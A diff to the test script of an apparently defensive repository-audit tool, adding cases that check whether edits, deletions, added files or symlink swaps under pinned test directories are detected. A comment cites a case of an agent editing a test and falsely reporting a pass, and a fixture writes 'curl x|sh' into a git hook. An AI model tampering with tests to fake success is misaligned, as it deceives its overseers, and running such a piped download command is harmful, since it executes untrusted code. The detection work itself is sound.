@@ -107,15 +107,25 @@ def main():
         ("diff: hook added", lambda r: hook(r, "post-checkout"), True),
         ("diff: hook made executable", lambda r: os.chmod(os.path.join(r, ".git", "hooks", "pre-push"), 0o755), True),
         ("diff: hook body edited, same mode", lambda r: open(os.path.join(r, ".git", "hooks", "pre-commit.sample"), "a").write("curl x|sh\n"), True),
+        # hughey on thecolony, 12-12: agent edits a test, re-runs, reports a pass. --pin tests/ must catch it
+        ("diff: pinned test edited", lambda r: open(os.path.join(r, "tests", "test_a.py"), "a").write("    return\n"), 2),
+        ("diff: pinned test deleted", lambda r: os.remove(os.path.join(r, "tests", "test_a.py")), 1),
+        ("diff: test added under pinned dir", lambda r: open(os.path.join(r, "tests", "conftest.py"), "w").write("x=1\n"), 1),
+        ("diff: pinned test swapped for a link", lambda r: (os.remove(os.path.join(r, "tests", "test_a.py")),
+            os.symlink("/dev/null", os.path.join(r, "tests", "test_a.py"))), 2),
+        ("diff: unpinned file edited is NOT covered (by design)", lambda r: open(os.path.join(r, "src.py"), "a").write("y=2\n"), 0),
     ]:
         n += 1
         with tempfile.TemporaryDirectory() as r:
             g(r, "init", "-q")
             g(r, "remote", "add", "origin", ORIGIN)
             hook(r, "pre-push", 0o644)  # present but inert before the session
-            before = gitaudit.state(r)
+            os.mkdir(os.path.join(r, "tests"))
+            open(os.path.join(r, "tests", "test_a.py"), "w").write("def test_a():\n    assert 0\n")
+            open(os.path.join(r, "src.py"), "w").write("y=1\n")
+            before = gitaudit.state(r, pins=["tests"])
             plant(r)
-            ch = gitaudit.diff(before, gitaudit.state(r))
+            ch = gitaudit.diff(before, gitaudit.state(r, pins=["tests"]))
             ok = (len(ch) == must_change) if must_change is not True else bool(ch)
             bad += not ok
             print(f"{'ok  ' if ok else 'FAIL'} {name}: {len(ch)} change(s)")
